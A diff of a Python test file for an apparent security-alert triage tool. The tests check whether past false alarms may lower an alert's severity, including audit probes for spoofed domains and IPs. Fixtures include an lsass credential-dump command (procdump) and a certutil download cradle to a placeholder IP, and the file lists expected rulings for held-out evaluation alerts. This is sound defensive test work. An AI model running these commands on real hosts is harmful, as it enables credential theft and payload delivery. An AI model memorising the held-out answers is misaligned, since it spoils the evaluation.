@@ -29,6 +29,7 @@ ALL_STATIC = {"get_file_overview", "analyze_imports", "analyze_sections", "analy
 CATS = {"lolbin_execution", "c2_beacon", "discovery"}
 FULL = ["T1071.001", "T1218.011", "T1033"]  # beacon, rundll32, discovery
 IP = ("ip", "198.51.100.23")
+HASH = ("sha256", "3b76d3abc5835558c440b9343545c88e03cd564a3f45b45c3be6f7ebd1c7f396")  # the alert's DLL
 
 
 def rule(db, alert=ALERT, cats=CATS, tools=ALL_STATIC):
@@ -55,7 +56,9 @@ def test_detections_carry_their_own_subjects():
     found = {d["category"]: d for d in detections(ALERT, CATS)}
     assert found["c2_beacon"]["kind"] == "network" and IP in found["c2_beacon"]["subjects"]
     assert ("host", "WS-FIN-11") not in found["c2_beacon"]["subjects"]  # host history can't explain a beacon
-    assert IP in found["lolbin_execution"]["subjects"]  # rundll32's own pid contacted it
+    # rundll32_user_path is not a network-type rule, so its destinations don't count (audit 2, finding 2);
+    # rundll32's command line names the DLL, so the DLL's hash does.
+    assert HASH in found["lolbin_execution"]["subjects"] and IP not in found["lolbin_execution"]["subjects"]
     assert ("host", "WS-FIN-11") in found["discovery"]["subjects"] and IP not in found["discovery"]["subjects"]
 
 
@@ -128,7 +131,7 @@ def test_D3_a_confirmed_incident_on_the_same_host_with_the_same_behavior_blocks(
 
 def test_D6_one_past_alert_must_explain_everything(make_db):
     # Beacon + rundll32 explained by a false positive, discovery by an unrelated authorization.
-    db = make_db(past("P-1", "false_positive", ["T1071.001", "T1218"], indicators=[IP]),
+    db = make_db(past("P-1", "false_positive", ["T1071.001", "T1218"], indicators=[IP, HASH]),
                  past("P-2", "benign_true_positive", ["T1033"], host="WS-FIN-11"))
     r = rule(db)
     assert r["severity"] is None and "no single past alert" in r["summary"]
@@ -236,7 +239,10 @@ def _sweep(alert: AlertBundle) -> tuple[set[str], set[str]]:
     ("eval/heldout3/alerts/HOLD3-16.json", "low"), ("eval/heldout3/alerts/HOLD3-18.json", "informational"),
     ("eval/heldout3/alerts/HOLD3-19.json", "informational"), ("eval/heldout4/alerts/HOLD4-01.json", "low"),
     ("eval/heldout4/alerts/HOLD4-02.json", "low"), ("eval/heldout4/alerts/HOLD4-03.json", "informational"),
-    ("eval/heldout4/alerts/HOLD4-05.json", "low"), ("eval/heldout4/alerts/HOLD4-06.json", "low"),
+    ("eval/heldout4/alerts/HOLD4-05.json", "low"),
+    # rundll32 from Temp calling a pentest server: the past alert matches only on the IP, and destinations
+    # explain only network-type process rules (audit 2, finding 2). Lost, in the safe direction.
+    ("eval/heldout4/alerts/HOLD4-06.json", None),
     ("eval/heldout4/alerts/HOLD4-04.json", None),  # regional subdomain of a past false positive's domain
 ])
 def test_v5_rulings_on_earlier_sets_that_v6_keeps(path, expected):
@@ -373,11 +379,13 @@ def test_v3_still_shows_raw_history(monkeypatch, make_db):
 
 
 def test_v6_without_a_ruling_backstops_a_low_draft(monkeypatch, make_db):
-    # No history at all: the writer says low twice on a beacon; the checker asks for a reason each round.
+    # No history at all: the writer says low on a beacon; the checker asks for a reason on the first
+    # draft only, and accepts the low after that (Kaushik's decision on audit 2, finding 12).
     result, texts, _ = _run_v6(monkeypatch, make_db, "v6", ["low", "low", "low"], [])
     assert result.ok, result.error
     assert result.state["history_ruling"]["severity"] is None
     assert "the history check (HX-1) does not lower it" in texts[1]
+    assert all("the history check (HX-1) does not lower it" not in t for t in texts[2:])
     assert result.state["report"]["severity"] == "low"  # soft: nothing is forced
 
 
@@ -448,3 +456,120 @@ def test_audit6_8_revision_requests_also_withhold_raw_history(monkeypatch, make_
     assert result.ok, result.error and len(texts) >= 2
     for text in texts:
         assert "matched PA-9" not in text and "TI-3" not in text and "withheld under policy v6" in text
+
+
+def test_backstop_replaces_the_strong_signal_message_instead_of_adding_a_second_one():
+    strong = {"key_findings": [{"description": "beacon", "evidence_ids": ["LN-1"], "signal": "strong"}]}
+    kw = {"merged": strong, "ceiling": ("high", "strongest behavior: c2_beacon"), "history": {"severity": None}}
+    with_backstop = find_issues(_draft("low"), {"LN-1"}, backstop=True, **kw)
+    assert [i["kind"] for i in with_backstop] == ["severity_mismatch"] and "HX-1" in with_backstop[0]["detail"]
+    later_round = find_issues(_draft("low"), {"LN-1"}, backstop=False, **kw)
+    assert [i["kind"] for i in later_round] == ["severity_mismatch"]  # the old strong-signal rule still applies
+
+
+# ---------------------------------------------------------------- second audit, Kaushik's decisions A, B, C
+
+T0 = "2026-11-18T13:{:02d}:00+00:00"
+FP_DOMAIN = "telemetry.vendor.example"
+
+
+def _conns(ip, domain, n=10, pid=None, labels=None):
+    labels = labels or [domain] * n
+    return [{"timestamp": T0.format(i), "pid": pid, "src_ip": "10.0.0.5", "dst_ip": ip, "dst_port": 443,
+             "bytes_out": 500, "domain": labels[i]} for i in range(n)]
+
+
+def _q(name, ips=(), minute=0):
+    return {"timestamp": T0.format(minute), "query": name, "response_ips": list(ips)}
+
+
+def _bare(**kw) -> AlertBundle:
+    return AlertBundle.model_validate({"alert_id": "A-1", "title": "t", "source": "EDR", "host": "WS-1", **kw})
+
+
+def _proc(pid, ppid, image, cmd, minute=0):
+    return {"timestamp": T0.format(minute), "pid": pid, "ppid": ppid, "image": image, "command_line": cmd}
+
+
+LSASS = _proc(500, 1, r"C:\Users\Public\p.exe", "procdump64.exe -ma lsass.exe lsass.dmp")
+
+
+def test_A_a_domain_label_alone_does_not_count(make_db):
+    # Audit 2 probe P1: a beacon to a never-seen IP whose connections carry a past false alarm's domain.
+    db = make_db(past("FP-1", "false_positive", ["T1071.001"], indicators=[("domain", FP_DOMAIN)]))
+    spoof = _bare(network_connections=_conns("203.0.113.99", FP_DOMAIN))
+    assert history_ruling_v6(spoof, {"c2_beacon"}, None, db)["severity"] is None
+
+
+def test_A_a_domain_counts_when_the_alerts_dns_resolves_it_to_that_ip(make_db):
+    db = make_db(past("FP-1", "false_positive", ["T1071.001"], indicators=[("domain", FP_DOMAIN)]))
+    seen = _bare(network_connections=_conns("203.0.113.99", FP_DOMAIN), dns_queries=[_q(FP_DOMAIN, ["203.0.113.99"])])
+    r = history_ruling_v6(seen, {"c2_beacon"}, None, db)
+    assert r["severity"] == "informational" and r["explainer"] == "FP-1"
+
+
+def test_A_the_dns_answer_must_point_at_the_same_ip(make_db):
+    db = make_db(past("FP-1", "false_positive", ["T1071.001"], indicators=[("domain", FP_DOMAIN)]))
+    other = _bare(network_connections=_conns("203.0.113.99", FP_DOMAIN), dns_queries=[_q(FP_DOMAIN, ["192.0.2.10"])])
+    assert history_ruling_v6(other, {"c2_beacon"}, None, db)["severity"] is None
+
+
+def test_A_every_connection_must_carry_the_same_domain(make_db):
+    # Audit 2 probe P2: only the first connection carries the past false alarm's domain.
+    db = make_db(past("FP-1", "false_positive", ["T1071.001"], indicators=[("domain", FP_DOMAIN)]))
+    labels = [FP_DOMAIN] + ["evil.example"] * 9
+    mixed = _bare(network_connections=_conns("203.0.113.99", None, labels=labels),
+                  dns_queries=[_q(FP_DOMAIN, ["203.0.113.99"])])
+    assert history_ruling_v6(mixed, {"c2_beacon"}, None, db)["severity"] is None
+
+
+def test_B_a_childs_connection_does_not_explain_its_parents_lsass_dump(make_db):
+    # Audit 2 probe P7: a child of the dumping process makes one connection to a past false alarm's IP.
+    db = make_db(past("FP-7", "false_positive", ["T1003.001"], indicators=[("ip", "192.0.2.77")]))
+    child = _proc(501, 500, r"C:\Program Files\Vendor\agent.exe", "agent.exe --check", minute=1)
+    a = _bare(host=None, process_events=[LSASS, child], network_connections=_conns("192.0.2.77", None, n=1, pid=501))
+    assert history_ruling_v6(a, {"credential_theft"}, None, db)["severity"] is None
+
+
+def test_B_destinations_do_not_explain_a_non_network_rule_even_from_the_same_process(make_db):
+    db = make_db(past("FP-7", "false_positive", ["T1003.001"], indicators=[("ip", "192.0.2.77")]))
+    a = _bare(host=None, process_events=[LSASS], network_connections=_conns("192.0.2.77", None, n=1, pid=500))
+    assert history_ruling_v6(a, {"credential_theft"}, None, db)["severity"] is None
+
+
+def test_B_a_download_cradle_is_explained_by_its_own_destination(make_db):
+    db = make_db(past("FP-8", "false_positive", ["T1105"], indicators=[("ip", "192.0.2.88")]))
+    cradle = _proc(600, 1, r"C:\Windows\System32\certutil.exe", "certutil -urlcache -f http://192.0.2.88/a a.txt")
+    a = _bare(host=None, process_events=[cradle], network_connections=_conns("192.0.2.88", None, n=1, pid=600))
+    r = history_ruling_v6(a, {"payload_download"}, None, db)
+    assert r["severity"] == "informational" and r["explainer"] == "FP-8"
+
+
+def test_B_the_file_hash_explains_only_the_process_that_is_the_file(make_db):
+    # Audit 2 probe P13: a past false alarm on the file's hash, and an LSASS dump by another process.
+    sha = "ab" * 32
+    db = make_db(past("FP-13", "false_positive", ["T1003.001"], indicators=[("sha256", sha)]))
+    other = _bare(host=None, file={"file_name": "tool.exe", "sha256": sha}, process_events=[LSASS])
+    assert history_ruling_v6(other, {"credential_theft"}, None, db)["severity"] is None
+    itself = _bare(host=None, file={"file_name": "p.exe", "sha256": sha}, process_events=[LSASS])
+    r = history_ruling_v6(itself, {"credential_theft"}, None, db)
+    assert r["severity"] == "informational" and r["explainer"] == "FP-13"
+
+
+WORDS = ["bluesky-river.example", "green-apple.example", "fast-train.example", "cold-winter.example",
+         "tall-tree.example", "red-house.example"]
+
+
+@pytest.mark.parametrize("decoy", ["old-print-server.corp.example", "zz.old-print-server.corp.example"])
+def test_C_one_known_failed_name_does_not_explain_a_burst(make_db, decoy):
+    # Audit 2 probes P4 and P4b: six new failed lookups plus one of a past false alarm's name (or a child).
+    db = make_db(past("FP-2", "false_positive", ["T1568.002"], indicators=[("domain", "old-print-server.corp.example")]))
+    burst = _bare(dns_queries=[_q(w, minute=i) for i, w in enumerate(WORDS)] + [_q(decoy, minute=9)])
+    assert history_ruling_v6(burst, {"dga"}, None, db)["severity"] is None
+
+
+def test_C_a_past_alert_covering_every_failed_name_explains_the_burst(make_db):
+    db = make_db(past("FP-3", "false_positive", ["T1568.002"], indicators=[("domain", w) for w in WORDS]))
+    burst = _bare(dns_queries=[_q(w, minute=i) for i, w in enumerate(WORDS)])
+    r = history_ruling_v6(burst, {"dga"}, None, db)
+    assert r["severity"] == "informational" and r["explainer"] == "FP-3"
